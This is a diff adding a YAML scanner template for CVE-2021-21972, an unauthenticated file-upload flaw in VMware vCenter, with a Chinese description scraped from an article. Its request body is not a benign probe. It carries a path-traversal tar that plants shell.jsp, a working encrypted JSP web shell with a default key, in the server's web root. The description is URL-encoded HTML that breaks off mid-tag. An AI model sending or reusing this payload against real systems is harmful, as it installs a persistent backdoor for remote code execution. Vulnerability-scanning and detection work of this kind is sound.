@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-6293'
+Name: 'Vmware vcenter 未授权任意文件上传 (CVE-2021-21972) 复现'
+CVEId: 'CVE-2021-21972'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/ui/vropspluginui/rest/services/uploadova'
+    Headers: |-
+      Accept: application/json
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryH8GoragzRFVTw1VD
+    PostData: |-
+      ------WebKitFormBoundaryH8GoragzRFVTw1VD
+      Content-Disposition: form-data;
+      Content-Type: text/plain
+      ../../usr/lib/vmware-vsphere-ui/server/work/deployer/s/global/42/0/h5ngc.war/resources/0000755000000000000000000000000014015431210027145 5ustar  rootroot../../usr/lib/vmware-vsphere-ui/server/work/deployer/s/global/42/0/h5ngc.war/resources/shell.jsp0000644000000000000000000000117114015430711030777 0ustar  rootroot<%@page import="java.util.*,javax.crypto.*,javax.crypto.spec.*"%><%!class U extends ClassLoader{U(ClassLoader c){super(c);}public Class g(byte []b){return super.defineClass(b,0,b.length);}}%><%if (request.getMethod().equals("POST")){String k="e45e329feb5d925b";/*该密钥为连接密码32位md5值的前16位，默认连接密码rebeyond*/session.putValue("u",k);Cipher c=Cipher.getInstance("AES");c.init(2,new SecretKeySpec(k.getBytes(),"AES"));new U(this.getClass().getClassLoader()).g(c.doFinal(new sun.misc.BASE64Decoder().decodeBuffer(request.getReader().readLine()))).newInstance().equals(pageContext);}/*1kdnwbry2LyI7pyA*/%>
+      ------WebKitFormBoundaryH8GoragzRFVTw1VD--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Vmware vcenter 未授权任意文件上传 (CVE-2021-21972) 复现
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/jI3kMCq5FMnNkgvKr1tFMg"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685465822706.png" alt="image"%3E%3C/p%3E
+  %3Cp%3EVmware vcenter 未授权任意文件上传%3C/p%3E
+  %3Cp%3E(CVE-2021-21972)%3C/p%3E
+  %3Cp%3E一、漏洞简介%3C/p%3E
+  %3Cp%3EVMware 是一家云基础架构和移动商务解决方案厂商，提供基于 VMware 的虚拟化解决方案。%3C/p%3E
+  %3Cp%3E高危严重漏洞：%3C/p%3E
+  %3Cp%3E在 CVE-2021-21972 VMware vCenter Server 远程代码漏洞 中，攻击者可直接通过 443 端口构造恶意请求，执行任意代码，控制 vCenter。%3C/p%3E
+  %3Cp%3E漏洞为任意文件上传:%3C/p%3E
+  %3Cp%3E存在问题的接口为%3C/p%3E
+  %3Cp%3E/ui/vropspluginui/rest/services/uploadova，%3C/p%3E
+  %3Cp%3E完整路径%3C/p%3E
+  %3Cp%3E（https://ip:port/ui/vropspluginui/rest/services/uploadova）%3C/p%3E
+  %3Cp%3E二、影响版本%3C/p%3E
+  %3Cp%3EVMware vCenter Server 7.0 系列 < 7.0.U1c%3C/p%3E
+  %3Cp%3EVMware vCenter Server 6.7 系列 < 6.7.U3l%3C/p%3E
+  %3Cp%3EVMware vCenter Server 6.5 系列 < 6.5 U3n%3C/p%3E
+  %3Cp%3EVMware ESXi 7.0 系列 < ESXi70U1c-17325551%3C/p%3E
+  %3Cp%3EVMware ESXi 6.7 系列 < ESXi670-202102401-SG%3C/p%3E
+  %3Cp%3EVMware ESXi 6.5 系列 < ESXi650-202102101-SG%3C/p%3E
+  %3Cp%3E三、环境准备 & 漏洞复现%3C/p%3E
+  %3Cpre class="brush
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-12421）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112421
+  https://mp.weixin.qq.com/s/jI3kMCq5FMnNkgvKr1tFMg
+  https://ip:port/ui/vropspluginui/rest/services/uploadova）%3C/p%3E
+  https://cld16.irans3.com/dlir-s3/VMware-VMvisor-Installer-7.0.0-15843807.x86_64.iso
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Vmware vcenter 未授权任意文件上传 (CVE-2021-21972) 复现
+    Description: |
+      【语料描述】Vmware vcenter 未授权任意文件上传 (CVE-2021-21972) 复现
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/jI3kMCq5FMnNkgvKr1tFMg"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685465822706.png" alt="image"%3E%3C/p%3E
+      %3Cp%3EVmware vcenter 未授权任意文件上传%3C/p%3E
+      %3Cp%3E(CVE-2021-21972)%3C/p%3E
+      %3Cp%3E一、漏洞简介%3C/p%3E
+      %3Cp%3EVMware 是一家云基础架构和移动商务解决方案厂商，提供基于 VMware 的虚拟化解决方案。%3C/p%3E
+      %3Cp%3E高危严重漏洞：%3C/p%3E
+      %3Cp%3E在 CVE-2021-21972 VMware vCenter Server 远程代码漏洞 中，攻击者可直接通过 443 端口构造恶意请求，执行任意代码，控制 vCenter。%3C/p%3E
+      %3Cp%3E漏洞为任意文件上传:%3C/p%3E
+      %3Cp%3E存在问题的接口为%3C/p%3E
+      %3Cp%3E/ui/vropspluginui/rest/services/uploadova，%3C/p%3E
+      %3Cp%3E完整路径%3C/p%3E
+      %3Cp%3E（https://ip:port/ui/vropspluginui/rest/services/uploadova）%3C/p%3E
+      %3Cp%3E二、影响版本%3C/p%3E
+      %3Cp%3EVMware vCenter Server 7.0 系列 < 7.0.U1c%3C/p%3E
+      %3Cp%3EVMware vCenter Server 6.7 系列 < 6.7.U3l%3C/p%3E
+      %3Cp%3EVMware vCenter Server 6.5 系列 < 6.5 U3n%3C/p%3E
+      %3Cp%3EVMware ESXi 7.0 系列 < ESXi70U1c-17325551%3C/p%3E
+      %3Cp%3EVMware ESXi 6.7 系列 < ESXi670-202102401-SG%3C/p%3E
+      %3Cp%3EVMware ESXi 6.5 系列 < ESXi650-202102101-SG%3C/p%3E
+      %3Cp%3E三、环境准备 & 漏洞复现%3C/p%3E
+      %3Cpre class="brush
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-12421）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-12421)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-12421). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
